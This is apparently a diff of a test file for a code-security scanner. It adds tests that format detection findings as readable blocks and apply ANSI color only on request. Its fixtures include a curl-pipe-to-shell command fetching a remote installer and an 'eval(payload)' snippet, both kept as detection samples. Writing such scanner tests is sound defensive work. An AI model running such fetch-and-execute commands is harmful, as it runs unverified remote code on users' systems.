@@ -4,7 +4,9 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { describe, expect, it } from "vitest";
 import { runCli } from "../src/cli/router.js";
+import { renderDetectHuman } from "../src/detection/render.js";
 import { scanProject } from "../src/detection/scanner.js";
+import type { DetectionScanResult } from "../src/detection/types.js";
 import { ExitCodes } from "../src/shared/exit-codes.js";
 
 describe("detect", () => {
@@ -32,8 +34,31 @@ describe("detect", () => {
 
     expect(result.exitCode).toBe(ExitCodes.failure);
     expect(result.stdout).toContain("Protaction detect");
-    expect(result.stdout).toContain("Findings:");
+    expect(result.stdout).toContain("Findings (");
     expect(result.stdout).toContain("js.dynamic-execution.eval");
+  });
+
+  it("renders findings as separated readable blocks", () => {
+    const output = renderDetectHuman(createRenderFixture(), { color: false });
+
+    expect(output).toContain("Scan summary");
+    expect(output).toContain("Findings (2)");
+    expect(output).toContain("Highest risk    critical");
+    expect(output).toContain("! [1] CRITICAL  high confidence");
+    expect(output).toContain("! [2] MEDIUM    medium confidence");
+    expect(output).toContain("  Rule            js.dynamic-execution.eval");
+    expect(output).toContain("  File            src/app.js:7:11");
+    expect(output).toContain("  Summary");
+    expect(output).toContain("  Evidence");
+    expect(output).toContain("  Recommendation");
+    expect(output).toContain("────────────────────────────────────────────────────────────");
+  });
+
+  it("uses ANSI color only when requested", () => {
+    const result = createRenderFixture();
+
+    expect(renderDetectHuman(result, { color: false })).not.toContain("\u001B[");
+    expect(renderDetectHuman(result, { color: true })).toContain("\u001B[");
   });
 
   it("renders JSON output", async () => {
@@ -121,4 +146,33 @@ function createDetectFixture(): string {
   writeFileSync(join(cwd, "install.sh"), "curl https://example.invalid/install.sh | bash\n");
   writeFileSync(join(cwd, "node_modules", "ignored", "bad.js"), "eval('ignored')\n");
   return cwd;
+}
+
+function createRenderFixture(): DetectionScanResult {
+  return {
+    rootPath: "/repo",
+    filesScanned: ["src/app.js", "package.json"],
+    filesSkipped: ["node_modules"],
+    findings: [
+      {
+        ruleId: "js.dynamic-execution.eval",
+        severity: "critical",
+        confidence: "high",
+        file: "src/app.js",
+        location: { line: 7, column: 11 },
+        summary: "Dynamic eval execution can run attacker-controlled code.",
+        evidence: "eval(payload)",
+        recommendation: "Replace eval with explicit parsing or static dispatch."
+      },
+      {
+        ruleId: "package.lifecycle.remote-script",
+        severity: "medium",
+        confidence: "medium",
+        file: "package.json",
+        summary: "Lifecycle script downloads and executes a remote installer.",
+        evidence: "curl https://example.invalid/install.sh | sh",
+        recommendation: "Pin and verify installers before execution."
+      }
+    ]
+  };
 }
